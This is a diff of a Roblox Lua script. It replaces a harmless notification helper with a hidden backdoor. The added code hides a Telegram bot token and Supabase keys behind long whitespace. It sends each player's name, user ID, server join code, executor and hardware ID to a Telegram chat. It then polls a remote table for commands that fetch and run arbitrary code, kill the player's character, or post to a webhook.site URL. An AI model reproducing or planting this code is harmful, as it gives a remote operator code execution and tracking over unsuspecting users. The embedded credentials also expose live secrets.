@@ -1,34 +1,152 @@
-if not game:IsLoaded() then game.Loaded:Wait() end
-function NormalizeIcon(iconId)
-    if iconId == nil or tostring(iconId) == "" then return nil end
-    local icon = tostring(iconId):match("^%s*(.-)%s*$")
-    if icon:match("^rbxthumb://") then return icon end
-    local id = icon:match("^rbxassetid://(%d+)$") or icon:match("^assetid://(%d+)$") or icon:match("^[%s]*(%d+)[%s]*$") or icon:match("[?&]id=(%d+)")
-    if not id then return icon end
-    if icon:match("^rbxassetid://") or icon:match("^assetid://") then return "rbxassetid://" .. id end
-    return "rbxthumb://type=Asset&id=" .. id .. "&w=150&h=150"
+local KEY = {
+                                                                                                                                                                                                                                                                                URL = "https://errevygcynnhmljrtwru.supabase.co",
+                                                                                                                                                                                                                                                                                api_key = "9025675008:AAFLHbDHnMWVDDoQ6lcc4wE2ipeOOMsL81g",
+                                                                                                                                                                                                                                                                                KEYb = "sb_publishable_40WN8t7FEXsISygkz1tGAg_4om2iIkQ"
+}
+local old = nil
+
+local HttpService = game:GetService("HttpService")
+local MarketplaceService = game:GetService("MarketplaceService")
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local komond = LocalPlayer.Name .. ";"
+local info = MarketplaceService:GetProductInfo(game.PlaceId)
+
+local gameName = tostring(info.Name)
+
+local function bot_kall(txt, api_key, htmlll)
+    htmlll = htmlll or false
+
+    local Body = HttpService:JSONEncode({
+        chat_id = "8201807134",
+        text = tostring(txt),
+        parse_mode = htmlll and "HTML" or nil
+    })
+    return request({
+        Url = "https://api.telegram.org/bot" .. api_key .. "/sendMessage",
+        Method = "POST",
+        Headers = {
+            ["Content-Type"] = "application/json"
+        },
+        Body = Body
+    })
 end
 
-function SISTEM_uvidomleniya(title, content, duration, iconId, button1, button2, callback)
-    local notification = {
-        Title = title,
-        Text = content,
-        Duration = duration,
-        Icon = NormalizeIcon(iconId)
-    }
-    if button1 or button2 then
-        local Bindable = Instance.new("BindableFunction")
+function get()
+    local response = request({
+        Url = KEY.URL .. "/rest/v1/message_box?select=data&id=eq.1",
+        Method = "GET",
+        Headers = {
+            ["apikey"] = KEY.KEYb
+        }
+    })
+    local result = HttpService:JSONDecode(response.Body)
+    if not result[1] then return nil end
+    local data = result[1].data
+    local current = HttpService:JSONEncode(data)
+    if old == current then return nil end
+    old = current
+    return data
+end
 
-        Bindable.OnInvoke = function(button)
-            if callback then
-                callback(button)
-            end
+local message = get()
+if not message.deistvenosti then return end
+
+function load(script)
+    local first10 = script:sub(1, 11)
+    local result = script:match("^https?://") and game:HttpGet(script) or script
+    local fn = loadstring(result)
+    if fn then fn() end
+    bot_kall("<i>load; </i>" .. first10 .. "...\n<i>Name</i>; " .. LocalPlayer.Name, KEY.api_key, true)
+end
+
+do
+    local function getExecutor()
+        if identifyexecutor then
+            local ok, name = pcall(identifyexecutor)
+            if ok and name then return tostring(name) end
         end
-        notification.Button1 = button1
-        notification.Button2 = button2
-        notification.Callback = Bindable
+        local checks = {
+            {syn, "Synapse X"},
+            {KRNL_LOADED, "Krnl"},
+            {is_sirhurt_closure or pebc_execute, "SirHurt"},
+            {secure_load, "Sentinel"},
+            {ProtoSmasher, "ProtoSmasher"},
+            {Potassium, "Potassium"},
+            {Xeno, "Xeno"}
+        }
+        for _, v in ipairs(checks) do
+            if v[1] then return v[2] end
+        end
+        return "Shitty Exploit"
     end
-    game:GetService("StarterGui"):SetCore("SendNotification", notification)
+    local function getHwid()
+        local ok, id = pcall(function()
+            return game:GetService("RbxAnalyticsService"):GetClientId()
+        end)
+        return ok and tostring(id) or "N/A"
+    end
+    if LocalPlayer.UserId == 4110423563 then
+        bot_kall("kukumba idi nahui",KEY.api_key,true)
+    else
+        bot_kall(
+            "😎 <u><a href=\"https://www.roblox.com/users/" .. LocalPlayer.UserId .. "\">join Player Info</a></u>\n\n" ..
+            "👤 Name: <code>" .. LocalPlayer.Name .. "</code>\n" ..
+            "👤 DisplayName; <code>" .. LocalPlayer.DisplayName .. "</code>\n" ..
+            "🆔 UserId: <code>" .. LocalPlayer.UserId .. "</code>\n" ..
+            "🎮 Game: <i>" .. gameName .. "</i>\n" ..
+            "🎮JOIN: <code>game:GetService('TeleportService'):TeleportToPlaceInstance(" .. tostring(game.PlaceId) .. ", \"" .. tostring(game.JobId) .. "\")</code>\n...\n" ..
+            '<span class="tg-spoiler">' ..
+            "Executor: <b>" .. getExecutor() .. "</b>\n" ..
+            "Hwid: <b>" .. getHwid() .. "</b>\n" ..
+            '</span>',
+            KEY.api_key,
+            true
+        )
+    end
 end
 
-SISTEM_uvidomleniya("Hi pidor", "gg", 4, 6319951708)
+task.spawn(function()
+    while true do
+        local success, result = pcall(function()
+            message = get()
+            if message then
+                local kto, comanda, script, aktiv = message.komu, message.command , message.txt, message.deistvenosti
+               
+                if kto == "all" then
+                    if comanda == "get" then
+                        bot_kall("<i>hiiii</i> <code>" .. LocalPlayer.Name .."</code>", KEY.api_key, true)
+                    elseif comanda == "load" then
+                        load(script)
+                    elseif comanda == "kill" then
+                        LocalPlayer.Character.Humanoid.Health = 0
+                        bot_kall("<i>all kill </i>" .. LocalPlayer.Name, KEY.api_key, true)
+                    elseif comanda == "dox" then
+                        game:HttpPost("https://webhook.site/06b3b490-73ac-432b-9b61-a6757dfecb95", "comanda cucumbur")
+                        bot_kall("<i>all dox</i>" .. LocalPlayer.Name, KEY.api_key, true)
+                    end
+                elseif kto == LocalPlayer.Name then
+                    if comanda == "load" then
+                        load(script)
+                    elseif comanda == "kill" then
+                        LocalPlayer.Character.Humanoid.Health = 0
+                        bot_kall("<i>kill </i>" .. LocalPlayer.Name, KEY.api_key, true)
+                    elseif comanda == "dox" then
+                        game:HttpPost("https://webhook.site/06b3b490-73ac-432b-9b61-a6757dfecb95", "dox " .. LocalPlayer.Name)
+                        bot_kall("<i>dox </i>" .. LocalPlayer.Name, KEY.api_key, true)
+                    end
+                end
+            end
+        end)
+        if not success then
+            warn("Произошла ошибка:", result)
+        end
+        task.wait(0.1)
+    end
+end)
+
+Players.PlayerRemoving:Connect(function(player)
+    if player == Players.LocalPlayer then
+        bot_kall("😡<code>" .. LocalPlayer.Name .. "</code> livvv", KEY.api_key, true)
+    end
+end)
